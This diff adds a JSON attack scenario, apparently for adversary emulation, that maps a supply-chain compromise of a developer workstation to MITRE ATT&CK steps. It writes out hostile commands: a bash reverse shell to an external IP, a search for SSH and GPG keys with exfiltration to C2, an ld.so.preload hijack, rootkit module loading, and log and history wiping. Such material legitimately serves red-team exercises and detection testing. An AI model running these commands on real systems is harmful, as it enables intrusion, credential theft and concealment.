@@ -1,0 +1,111 @@
+{
+  "scenario_name": "Supply Chain Backdoor via Compromised Developer Workstation",
+  "description": "Attacker targets a developer Linux workstation through spearphishing, steals SSH and signing keys, injects a backdoor into internal software builds, and deploys a persistent rootkit across production servers.",
+  "steps": [
+    {
+      "step": 1,
+      "tactic": "Initial Access",
+      "description": "Send a spearphishing email with a malicious attachment disguised as a code review request to a senior developer.",
+      "technique": "T1566.001 - Spearphishing Attachment",
+      "parameters": {
+        "filename": "code_review_PR4821.pdf",
+        "email_subject": "Urgent: Security audit findings - please review",
+        "target": "senior developer (dev-lead@corp.internal)",
+        "payload": "embedded shellcode via PDF exploit (CVE-2023-XXXX)",
+        "delivery": "phishing email from spoofed internal domain"
+      }
+    },
+    {
+      "step": 2,
+      "tactic": "Execution",
+      "description": "Execute a Unix reverse shell payload through the exploited PDF viewer to gain interactive access to the developer workstation.",
+      "technique": "T1059.004 - Unix Shell",
+      "parameters": {
+        "command": "bash -i >& /dev/tcp/185.220.101.5/8443 0>&1",
+        "interpreter": "/bin/bash",
+        "trigger": "PDF exploit on xpdf/evince",
+        "c2_host": "185.220.101.5",
+        "c2_port": 8443
+      }
+    },
+    {
+      "step": 3,
+      "tactic": "Credential Access",
+      "description": "Steal SSH private keys and GPG code-signing keys from the developer home directory for lateral movement and build tampering.",
+      "technique": "T1552.004 - Private Keys",
+      "parameters": {
+        "key_paths": [
+          "/home/devlead/.ssh/id_rsa",
+          "/home/devlead/.ssh/id_ed25519",
+          "/home/devlead/.gnupg/secring.gpg"
+        ],
+        "command": "find /home/devlead -name '*.pem' -o -name 'id_*' -o -name '*.gpg' 2>/dev/null",
+        "exfil_method": "base64 encode and POST to C2"
+      }
+    },
+    {
+      "step": 4,
+      "tactic": "Defense Evasion",
+      "description": "Inject a malicious shared library into the build pipeline using dynamic linker hijacking to backdoor compiled binaries.",
+      "technique": "T1574.006 - Dynamic Linker Hijacking",
+      "parameters": {
+        "malicious_lib": "/home/devlead/.local/lib/libssl.so.1.1",
+        "ld_preload_path": "/etc/ld.so.preload",
+        "command": "echo '/home/devlead/.local/lib/libssl.so.1.1' >> /etc/ld.so.preload",
+        "hook_target": "build system (cmake/make invocations)"
+      }
+    },
+    {
+      "step": 5,
+      "tactic": "Lateral Movement",
+      "description": "Use stolen SSH keys to authenticate to CI/CD build servers and production hosts without triggering password-based alerts.",
+      "technique": "T1021.004 - SSH",
+      "parameters": {
+        "command": "ssh -i /home/devlead/.ssh/id_rsa ci-runner@build-server.corp.internal",
+        "stolen_key": "/home/devlead/.ssh/id_rsa",
+        "target_hosts": [
+          "build-server.corp.internal",
+          "prod-app01.corp.internal",
+          "prod-app02.corp.internal"
+        ]
+      }
+    },
+    {
+      "step": 6,
+      "tactic": "Persistence",
+      "description": "Deploy a kernel module rootkit on production servers to maintain stealth access and hide malicious processes and network connections.",
+      "technique": "T1547.006 - Kernel Modules and Extensions",
+      "parameters": {
+        "module_name": "netfilter_helper.ko",
+        "command": "insmod /lib/modules/$(uname -r)/kernel/net/netfilter/netfilter_helper.ko",
+        "auto_load": "added to /etc/modules-load.d/security.conf",
+        "capabilities": [
+          "hide PID",
+          "hide network socket",
+          "backdoor SSH on port 65534"
+        ]
+      }
+    },
+    {
+      "step": 7,
+      "tactic": "Defense Evasion",
+      "description": "Clear shell history, system logs, and authentication logs across all compromised hosts to remove traces of the intrusion.",
+      "technique": "T1070.002 - Clear Linux or Mac System Logs",
+      "parameters": {
+        "commands": [
+          "truncate -s 0 /var/log/auth.log",
+          "truncate -s 0 /var/log/syslog",
+          "truncate -s 0 /var/log/kern.log",
+          "history -c && unset HISTFILE",
+          "rm -f /home/*/.bash_history"
+        ],
+        "targets": [
+          "/var/log/auth.log",
+          "/var/log/syslog",
+          "/var/log/kern.log",
+          "bash history"
+        ]
+      }
+    }
+  ]
+}
